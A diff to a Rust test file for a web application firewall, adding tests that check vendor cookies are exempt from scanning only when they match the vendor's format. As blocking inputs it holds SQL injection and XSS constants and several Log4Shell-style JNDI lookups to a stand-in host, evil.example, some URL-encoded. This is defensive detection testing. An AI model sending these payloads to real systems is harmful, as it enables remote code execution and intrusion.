@@ -954,7 +954,7 @@ fn text_plain_body_scoring_around_the_sniff() {
 
 #[test]
 fn vendor_cookie_values_are_not_scanned_by_default() {
-    let abck = "0A1B2C3D4E5F~-1~YAAQabcdefghij==~-1~-1~-1";
+    let abck = "0A1B2C3D4E5F60718293A4B5C6D7E8F9~-1~YAAQabcdefghij==~-1~-1~-1";
     let p = crs_policy(false, |_| {});
     let (v, tx) = run(&p, get("/").h("cookie", format!("_abck={abck}")));
     assert_eq!(v.action, Action::Allow);
@@ -963,7 +963,11 @@ fn vendor_cookie_values_are_not_scanned_by_default() {
         &p,
         get("/").h("cookie", format!("mp_0f3a_mixpanel={SQLI}; bm_sz={XSS}")),
     );
-    assert_eq!(v.action, Action::Allow, "vendor cookie values are skipped");
+    assert_eq!(
+        v.action,
+        Action::Block,
+        "vendor cookie values without the vendor's format are scanned"
+    );
     for other in ["session", "_abck2", "ABCK"] {
         let (v, tx) = run(&p, get("/").h("cookie", format!("{other}={abck}")));
         assert_eq!(v.action, Action::Block, "{other}");
@@ -1203,6 +1207,92 @@ fn json_escapes_in_ordinary_text_bodies_stay_allowed() {
         assert_ne!(v.action, Action::Block, "{ct}: {body}: {:?}", tx.findings());
         assert!(!signature_hit(&tx), "{ct}: {body}");
     }
+}
+
+#[test]
+fn vendor_cookie_values_of_another_shape_are_scanned() {
+    let p = crs_policy(false, |_| {});
+    let abck = "FB3B65EAE4F826BEADB5E0B24410B884~-1~YAAQuBFFdkuSsVGSAQAAXYmjWwyc+xp6e7h8A/4vwYVfq==~-1~||0||~1719751110";
+    let anj = "dTM7k!M4/8CxrEQF']wIg2In5uCB>9!]taRKG]h<9Rkfl9RrTqOOkfz";
+    let mixpanel = "%7B%22distinct_id%22%3A%20%2219275e0e3c7199-00a2a5e1%22%2C%22%24initial_referrer%22%3A%20%22%24direct%22%7D";
+    for c in [
+        format!("_abck={abck}"),
+        format!("anj={anj}"),
+        format!("usprivacy=1YNN; anj={anj}; mp_forever21_mixpanel={mixpanel}"),
+    ] {
+        let (v, tx) = run(&p, get("/").h("cookie", &c));
+        assert_eq!(v.action, Action::Allow, "{c}: {:?}", tx.findings());
+    }
+    for c in [
+        format!("anj=1,session={SQLI}"),
+        format!("anj=1, session={SQLI}"),
+        format!("_abck={abck},session={SQLI}"),
+        format!("usprivacy=1YNN,session={SQLI}"),
+        format!("_parsely_x={SQLI}"),
+        format!("_parsely_visitor={SQLI}"),
+        format!("anj={XSS}"),
+        format!("mp_0f3a_mixpanel={SQLI}"),
+        format!("bm_sz={XSS}"),
+        "anj=${jndi:ldap://evil.example/a}".to_owned(),
+        "usprivacy=${jndi:ldap://evil.example/a}".to_owned(),
+        "mp_x_mixpanel=%7B%22a%22%3A%22%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D%22%7D"
+            .to_owned(),
+        format!("anj=dTM7k!M4{XSS}"),
+    ] {
+        let (v, tx) = run(&p, get("/").h("cookie", &c));
+        assert_eq!(v.action, Action::Block, "{c}: {:?}", tx.findings());
+    }
+    let (v, tx) = run(
+        &p,
+        get("/").h("cookie", "anj=dTM7k!M4${jndi:ldap://evil.example/a}"),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert!(has(&tx, "944150").is_some(), "{:?}", tx.findings());
+}
+
+#[test]
+fn rules_that_read_every_header_read_skipped_vendor_cookie_values() {
+    let p = crs_policy(false, |_| {});
+    let anj = format!("dTM7k!M4{XSS}");
+    assert!(fastwaf_engine::vendor_cookies::skips_value(
+        b"anj",
+        anj.as_bytes()
+    ));
+    let (v, tx) = run(&p, get("/").h("cookie", format!("anj={anj}")));
+    assert_eq!(v.action, Action::Block);
+    let hit = tx
+        .findings()
+        .iter()
+        .find(|f| f.rule.as_deref() == Some("941110"))
+        .unwrap_or_else(|| panic!("{:?}", tx.findings()));
+    assert_eq!(hit.field.as_deref(), Some("cookie:vendor"));
+    assert!(
+        hit.match_meta.as_ref().is_none_or(|m| m.snippet.is_none()),
+        "a vendor cookie value is never captured"
+    );
+    let lookup = "dTM7k!M4$%7Bjndi:ldap:%2F%2Fevil.example%2Fa%7D";
+    assert!(fastwaf_engine::vendor_cookies::skips_value(
+        b"anj",
+        lookup.as_bytes()
+    ));
+    let (v, tx) = run(&p, get("/").h("cookie", format!("anj={lookup}")));
+    assert_eq!(v.action, Action::Block);
+    assert!(has(&tx, "944150").is_some(), "{:?}", tx.findings());
+    let (_, tx) = run(&p, get("/").h("cookie", format!("session={SQLI}")));
+    let hits = tx
+        .findings()
+        .iter()
+        .filter(|f| f.rule.as_deref() == Some("942100"))
+        .count();
+    assert!(hits <= 1, "a rule scores once per request");
+}
+
+#[test]
+fn cookie_names_in_the_raw_cookie_header_are_not_read_as_markup() {
+    let p = crs_policy(false, |_| {});
+    let c = "OptanonAlertBoxClosed=2024-10-08T20:27:57.736Z; OneTrustPrevious=isIABGlobal=false&datestamp=Wed; onePageCheckout=1";
+    let (v, tx) = run(&p, get("/").h("cookie", c));
+    assert_eq!(v.action, Action::Allow, "{:?}", tx.findings());
 }
 
 fn run_partial(p: &Arc<CompiledPolicy>, r: R) -> (Verdict, Transaction) {
